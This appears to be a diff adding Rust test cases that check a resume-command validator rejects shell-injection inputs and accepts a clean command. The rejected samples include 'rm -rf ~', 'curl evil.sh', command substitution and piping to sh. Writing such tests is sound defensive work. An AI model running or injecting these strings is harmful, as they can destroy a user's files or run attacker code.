@@ -287,6 +287,25 @@ fn a_resume_command_is_kept_checked_and_cleared_with_the_summary() {
         Some(cmd)
     );
     assert_eq!(code(w.e.set_resume(&t.id, Some("a\nb"))), "USAGE");
+    for bad in [
+        "claude --resume x; rm -rf ~",
+        "claude --resume x && curl evil.sh",
+        "claude --resume $(id)",
+        "claude --resume `id`",
+        "claude --resume x | sh",
+        "claude --resume 'x'",
+        "claude  --resume x",
+        "--resume x",
+        "FOO=1 claude",
+        "claude > f",
+    ] {
+        assert_eq!(code(w.e.set_resume(&t.id, Some(bad))), "USAGE", "{bad}");
+    }
+    assert!(w
+        .e
+        .set_resume(&t.id, Some("codex resume abc-123_x.y"))
+        .is_ok());
+    w.e.set_resume(&t.id, Some(cmd)).unwrap();
     assert_eq!(code(w.e.set_resume(&t.id, Some(" "))), "USAGE");
     assert_eq!(code(w.e.set_resume(&t.id, Some(&"x".repeat(201)))), "USAGE");
     assert_eq!(w.e.get_task(&t.id).unwrap().resume.as_deref(), Some(cmd));
